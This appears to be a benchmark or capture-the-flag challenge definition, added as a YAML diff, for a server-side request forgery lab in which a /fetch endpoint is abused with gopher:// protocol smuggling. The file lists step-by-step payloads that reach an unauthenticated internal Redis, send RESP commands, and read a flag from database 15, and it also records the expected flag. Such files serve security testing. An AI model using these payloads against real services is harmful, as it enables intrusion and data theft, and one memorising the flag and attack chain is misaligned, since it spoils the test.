@@ -1,0 +1,64 @@
+name: APEX-021-25
+version: "1.0"
+category: ssrf
+subcategory: protocol_smuggling
+
+vulnerability:
+  type: Server-Side Request Forgery
+  subtype: Protocol Smuggling to Redis
+  cwe: CWE-918
+  cvss: 9.8
+  owasp: A10:2021 - Server-Side Request Forgery
+
+target:
+  primary_url: http://localhost:3000
+  vulnerable_endpoints:
+    - path: /fetch
+      method: GET
+      parameter: url
+      vulnerability: ssrf_protocol_smuggling
+
+internal_services:
+  redis:
+    host: redis
+    port: 6379
+    authentication: none
+    sensitive_database: 15
+
+attack_chain:
+  1:
+    name: SSRF Discovery
+    description: Identify that /fetch allows arbitrary URL fetching
+    payload: "/fetch?url=http://example.com"
+
+  2:
+    name: Internal Network Access
+    description: Confirm access to internal Redis
+    payload: "/fetch?url=http://redis:6379/"
+
+  3:
+    name: Protocol Identification
+    description: Test gopher:// protocol support
+    payload: "/fetch?url=gopher://redis:6379/_INFO"
+
+  4:
+    name: Redis Command Execution
+    description: Send Redis commands via gopher
+    payload: "gopher://redis:6379/_*1%0d%0a$4%0d%0aINFO%0d%0a"
+
+  5:
+    name: Flag Exfiltration
+    description: Select the internal logical database and read its secret key
+    payload: "gopher://redis:6379/_<RESP SELECT 15><RESP GET internal:flag>"
+
+expected_flag: FLAG{redis_ssrf_protocol_smuggling_rce}
+flag_location: Redis DB 15 key internal:flag
+
+testing:
+  automated: true
+  requires_encoding: true
+  manual_verification: |
+    1. Confirm SSRF with external URL
+    2. Access internal Redis
+    3. Craft gopher payload for Redis INFO
+    4. Select DB 15 and read internal:flag in the same gopher request
